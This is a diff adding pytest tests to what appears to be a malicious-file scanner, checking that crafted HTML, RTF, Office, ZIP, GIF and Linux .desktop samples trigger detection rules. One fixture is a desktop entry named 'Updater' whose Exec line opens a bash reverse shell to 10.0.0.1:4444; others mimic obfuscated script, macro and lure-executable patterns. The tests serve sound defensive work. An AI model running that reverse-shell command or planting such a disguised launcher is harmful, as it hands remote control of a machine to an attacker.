@@ -152,6 +152,63 @@ def test_clean_image_reveals_nothing(tmp_path, engine):
     assert report.revealed == []
 
 
+def test_html_active_content(tmp_path, engine):
+    html = b'<!DOCTYPE html><html><body onload="go()"><script>eval(atob("x"))</script>'
+    html += b'<iframe src="//evil"></iframe></body></html>'
+    ids = _rule_ids(_scan(tmp_path, "page.html", html, engine))
+    assert {"HTML_SCRIPT", "HTML_IFRAME", "HTML_EVENT_HANDLER", "HTML_OBFUSCATION"} <= ids
+
+
+def test_rtf_embedded_object(tmp_path, engine):
+    rtf = b"{\\rtf1\\ansi {\\object\\objemb {\\*\\objdata 01050000}}}"
+    assert "RTF_EMBEDDED_OBJECT" in _rule_ids(_scan(tmp_path, "doc.rtf", rtf, engine))
+
+
+def test_desktop_exec_reverse_shell(tmp_path, engine):
+    content = (
+        b"[Desktop Entry]\nType=Application\nName=Updater\n"
+        b'Exec=bash -c "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"\n'
+    )
+    report = _scan(tmp_path, "app.desktop", content, engine)
+    assert "BASH_SOCKET_SHELL_V1" in _rule_ids(report)
+    assert report.severity == "critical"
+
+
+def test_office_macro_and_zip_contents(tmp_path, engine):
+    import io
+    import zipfile
+
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as zf:
+        zf.writestr("word/document.xml", "<w/>")
+        zf.writestr("word/vbaProject.bin", b"\x00macro")
+    report = _scan(tmp_path, "invoice.docx", buf.getvalue(), engine)
+    assert "OFFICE_MACRO" in _rule_ids(report)
+    assert any("vbaProject.bin" in text for _s, text in report.revealed)
+
+
+def test_zip_embedded_executable_and_comment(tmp_path, engine):
+    import io
+    import zipfile
+
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w") as zf:
+        zf.writestr("readme.txt", "hi")
+        zf.writestr("setup.exe", b"MZ..")
+        zf.comment = b"please run setup.exe to win"
+    report = _scan(tmp_path, "free.zip", buf.getvalue(), engine)
+    assert "EMBEDDED_EXECUTABLE" in _rule_ids(report)
+    assert any("setup.exe to win" in text for _s, text in report.revealed)
+
+
+def test_gif_comment_revealed(tmp_path, engine):
+    msg = b"hidden in gif!"
+    gif = b"GIF89a" + b"\x01\x00\x01\x00\x00\x00\x00" + b"\x21\xfe" + bytes([len(msg)]) + msg
+    gif += b"\x00" + b"\x3b"
+    report = _scan(tmp_path, "anim.gif", gif, engine)
+    assert any(src == "GIF comment" and "hidden in gif" in text for src, text in report.revealed)
+
+
 def test_score_maps_to_severity_band(tmp_path, engine):
     report = _scan(tmp_path, "x.sh", b"#!/bin/sh\nchattr +i /tmp/a\n", engine)
     # FILE_IMMUTABLE_SET_V1 is 50 -> medium
